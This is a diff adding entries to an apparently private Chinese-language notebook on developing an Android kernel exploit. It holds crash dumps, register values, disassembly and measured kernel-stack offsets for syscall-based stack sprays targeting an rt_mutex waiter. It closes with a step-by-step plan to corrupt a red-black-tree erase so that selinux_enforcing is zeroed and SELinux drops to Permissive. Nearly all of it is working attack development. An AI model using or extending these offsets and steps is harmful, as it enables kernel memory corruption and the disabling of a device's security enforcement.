@@ -2800,3 +2800,61 @@ KP 里 `dead0000` 只出现在无关 kworker 栈（2 次）
 判定：`getenforce` 变 Permissive（判据 B）或 KP 的 x0 变成我们给的假锁地址
 （已备：G12_W_RIGHT / G12_W_OWNER / G12_BUF_OFF 三个开关都在 stamp_waiter 里现成）
 ```
+
+## A200–A204 载体几何实测（本轮把"猜偏移"变成"量出来的数"）
+
+### A200 ★ 操作错误：`pkill -f glf` 会杀掉 adb shell 自己（命令行含 "glf"）
+```
+必用：pkill -9 -x glf   （精确名匹配），然后 echo left=$(ps -A|grep -wc glf) 确认
+本轮前期多份 KP（77s/101s/165s 的 NULL deref）很可能来自残留进程，不是当次实验
+```
+
+### A201 设备上的 glf 会被换掉（再次踩坑）
+```
+推 glf3(a3)=750984fe… 后测到 md5 变成 8729dde7…（另一个构建）⇒ 后续一律用独立文件名
+glf2=bc508635(a2) glf3=750984fe(a3) glf4=0d336692(a4) glf5=81bafab2(a5)，运行前必须 md5sum
+```
+
+### A202 ★★ 链已经执行到 [7] 的 erase（设备实证，新配置）
+```
+KP1602 (glf3, pc=selinux_enforcing-8, right=0, MCAST 载体):
+  pc : rb_erase_cached+0x20/0x3f8     lr : rt_mutex_adjust_prio_chain+0x330/0x858
+  x4 : ffffff8023393b18               ← waiter = 栈基+0x3b18（A159 三次确认）
+  marks: stamp-done ret=-99 rr=-1 errno=99   ← MCAST setsockopt 失败
+反汇编 rb_erase_cached：
+  +0x00 ldp x9,x8,[x0,#8]   ; x9=node->rb_right, x8=node->rb_left
+  +0x20 ldr x10,[x9,#16]    ; **x9 被解引用** ⇒ 崩溃时 node->rb_right = 0x214
+⇒ 擦除的节点不是我们的喷涂块（否则 rb_right/rb_left 都是 0）
+```
+
+### A203 MCAST 失败根因：`gsr_source.sin_addr` 为 0 ⇒ -EADDRNOTAVAIL(99)
+```
+marks: mjoin r=0 errno=0 grp=0100ffef   （IP_ADD_MEMBERSHIP 成功）
+       stamp-done ret=-99 rr=-1 errno=99
+已打补丁 A201：*(uint32_t*)(buf+0x8c) = htonl(0x7f000001)（gsr_source.sin_addr）
+★注意：do_ip_setsockopt 的 copy_from_user 在 ip_mc_source 校验**之前**，
+  所以即便返回 -99，264B 也已经落到内核栈上（o78 里 [5] 通过即证据）
+```
+
+### A204 ★★★ 各载体落点实测（决定性）
+```
+sendmmsg(nm 128B)：stamp ret=0；KP1604 里我们的 pc 值 0xffffff800a4e51f8 出现在
+                    栈 addr 0xffffff8036adbc60 = base+0x3c60 = nm+0x40
+                    ⇒ nm 起点 = base+0x3c20 ⇒ 比 waiter(0x3b18) **高 0x108**，盖不到
+sigreturn(pt_regs)：只覆盖栈顶 ~0x110B（≈0x3e00 以上），盖不到 0x3b18（A197 毒值全 0 命中）
+pselect(1024)     ：A133/QEMU 0x3cc8；设备同类量级，同样盖不到 0x3b18
+MCAST(264B)       ：A164 旧记录 buf+0xb8 ↔ waiter->lock（buf = waiter-0x80 = 0x3a98）
+                    —— 本轮 o78 仍未命中，需用 G12_TAGS 重新标定（KP 的 x8/x9 是天然 oracle）
+⇒ **结论：需要一个起点 ≈ base+0x3ab0..0x3b10 的载体；现有四种都偏高 0x100~0x190**
+```
+
+### 下一轮（按顺序，全部现成开关）
+```
+1) MCAST 落点标定：G12_TAGS=1（每 8B = 0xAA…|k*8），崩溃时读 KP 的 **x8/x9**
+   ⇒ x9 = waiter+0x08 上的标签值、x8 = waiter+0x10 上的标签值 ⇒ 直接算出 buf 绝对地址
+2) 按算出的 buf 基址，把 pc/right/left/task/lock 写到 waiter 对应槽（STAMP_OFF 已参数化）
+3) 目标配置：pc=0xffffff800a4e51f8（parent=selinux_enforcing-8, 偶数=red ⇒ rebalance=NULL,
+   root->rb_node 不被污染）、right=0、left=0、task=G12_TASK_FROM_CUR、lock=base+0x100（owner=0）
+   ⇒ 期望 *(selinux_enforcing)=0 ⇒ getenforce=Permissive（判据 B）
+4) 若仍偏高：改 G12_STAMP_ADJ（timex 208B，注释记深度 0x2a8）或自定义更深 syscall 的栈缓冲
+```
